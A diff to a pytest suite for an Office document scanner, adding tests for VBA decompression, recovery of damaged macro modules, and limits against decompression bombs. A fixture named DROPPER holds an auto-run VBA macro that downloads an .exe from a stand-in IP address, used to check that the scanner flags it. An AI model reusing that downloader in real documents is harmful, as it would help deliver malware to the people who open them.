@@ -1,4 +1,7 @@
 """Office documents: VBA macros, remote templates, RTF exploit objects. Generated harmless samples."""
+import struct
+import time
+
 import pytest
 
 from zscan import documents
@@ -50,6 +53,20 @@ def test_decompress_size_limit():
         documents.decompress(ovba_compress(b"a" * 10000), limit=5000)
 
 
+def copied(units: int, length: int) -> bytes:
+    """A container of so many chunks, each one letter that is then repeated over and over."""
+    chunk, room = b"\x02a" + struct.pack("<H", length - 3), 4096 - length
+    assert 0 < length <= 4096 and room >= 0
+    return b"\x01" + (struct.pack("<H", 0xB000 | (len(chunk) + 2 - 3)) + chunk) * units
+
+
+def test_copies_that_overlap_themselves():
+    for length in (3, 17, 100, 4000):
+        assert documents.decompress(copied(3, length)) == (b"a" * (length + 1)) * 3
+    twice = b"\x01" + struct.pack("<H", 0xB000 | (6 + 2 - 3)) + b"\x08abc" + struct.pack("<H", 2 << 12 | 5)      # "abc", then 8 bytes from 3 back
+    assert documents.decompress(twice) == b"abc" + b"abcabcab"
+
+
 DROPPER = ('Sub AutoOpen()\r\n'
            '  Set x = CreateObject("MSXML2.XMLHTTP")\r\n'
            '  x.Open "GET", "http://203.0.113.9/a.exe", False\r\n'
@@ -84,6 +101,69 @@ def test_macros_found_without_a_dir_stream(scanner, tmp_path):
     doc = build_doc_with_macros({"Module1": vba_source(DROPPER)}, with_dir=False)
     rep = scan(scanner, tmp_path, "nodir.doc", doc)
     assert any(f.source == "macro" and f.severity == 4 for f in rep.findings)
+
+
+def project(**modules: bytes) -> bytes:
+    """A document with modules as they are stored, and nothing that says where their source starts."""
+    return build_cfb({"Macros": {"VBA": {name: data.ljust(4096, b"\0") for name, data in modules.items()}}})
+
+
+LONG = vba_source(DROPPER + "".join(f"' rest {i}\r\n" for i in range(2000)))
+THIRD = 1 + 2 * 4097        # where its third chunk starts, once it is packed
+
+
+def test_a_module_that_is_damaged_further_on():
+    """What was read up to there is kept: it may be all of the macro."""
+    source, packed, third = LONG, ovba_compress(LONG), THIRD
+    found = documents.extract_vba(project(Module1=b"\0" * 50 + packed[:third] + b"\xff\xff" + packed[third + 2:]))
+    assert found.modules == [("Macros/VBA/Module1", source[:2 * 3640])]
+    assert found.notes == ["VBA module Module1: only partly readable"]
+    data = build_doc_with_macros({"Module1": source})                   # and where the project says where it starts
+    at = data.index(packed[third - 100:third + 100]) + 100
+    assert documents.extract_vba(data[:at] + b"\xff\xff" + data[at + 2:]).modules == found.modules
+
+
+def test_the_longest_source_is_taken_when_none_is_whole():
+    """A short piece in front must not stand for the macro behind it."""
+    decoy = ovba_compress(b"Attribute VB_Name = 1\r\n") + b"\xff" * 10
+    found = documents.extract_vba(project(Module1=decoy + ovba_compress(LONG)[:THIRD] + b"\xff" * 10 + decoy))
+    assert [text for _name, text in found.modules] == [LONG[:2 * 3640]]
+
+
+EMPTY = b"\x00\xb0\x00"                                                  # a chunk with nothing in it
+
+
+@pytest.mark.parametrize("stream", [
+    b"\x01\x00\xb0\x00Attribut" * 250_000,                             # it ends at once
+    b"\x01\x08\xb0\x00Attribut" * 250_000,                             # one chunk, and then the next beginning
+    b"\x01\x05\x30\x00Attribut".ljust(4096, b"x") * 700,
+    b"".join(b"\x01" + struct.pack("<H", 0xB000 | (4092 - 12 * i - 1 - 3)) + b"\x00Attribut" for i in range(340)).ljust(4092)
+    + EMPTY * 1_000_000,                                                # many beginnings, and all go on with the same
+    b"\x01\x08\xb0\x00Attribut\xff" * 200_000 + b"\0" * 600_000 + b"x",  # ends, or zeros up to a last letter
+], ids=["ends", "one chunk", "stored", "one end", "zeros"])
+def test_looking_for_macro_source_is_quick(stream):
+    start = time.perf_counter()
+    documents.extract_vba(project(Module1=stream))
+    assert time.perf_counter() - start < 3
+
+
+def test_the_time_for_all_modules_together_is_limited(monkeypatch):
+    monkeypatch.setattr(documents, "MAX_ALL_SOURCE", 100_000)
+    many = b"\x01\x08\xb0\x00Attribut\xff" * 5000
+    found = documents.extract_vba(project(**{f"M{i}": many for i in range(50)}, Z=ovba_compress(vba_source(DROPPER))))
+    assert found.modules == [("Macros/VBA/M0", b"Attribut")]
+    assert found.notes[-1] == "more than 0 MB of VBA source: the rest not checked"
+
+
+def test_very_much_macro_source(monkeypatch):
+    """Five hundred modules of 4 MB each fit in a small file. Only so much of them is unpacked."""
+    monkeypatch.setattr(documents, "MAX_ALL_SOURCE", 3_000_000)
+    modules = {f"M{i}": copied(250, 4000) for i in range(20)}
+    data = build_cfb({"Macros": {"VBA": {"dir": ovba_compress(b"".join(
+        struct.pack("<HI", 0x1A, len(n)) + n.encode() + struct.pack("<HII", 0x31, 4, 0) + struct.pack("<HI", 0x2B, 0) for n in modules)), **modules}}})
+    found = documents.extract_vba(data)
+    assert 3_000_000 <= sum(len(text) for _name, text in found.modules) < 4_100_000 and len(found.modules) == 3
+    assert found.notes == ["more than 2 MB of VBA source: the rest not checked"]
 
 
 def test_docm_vba_project_inside_the_zip(scanner, tmp_path):
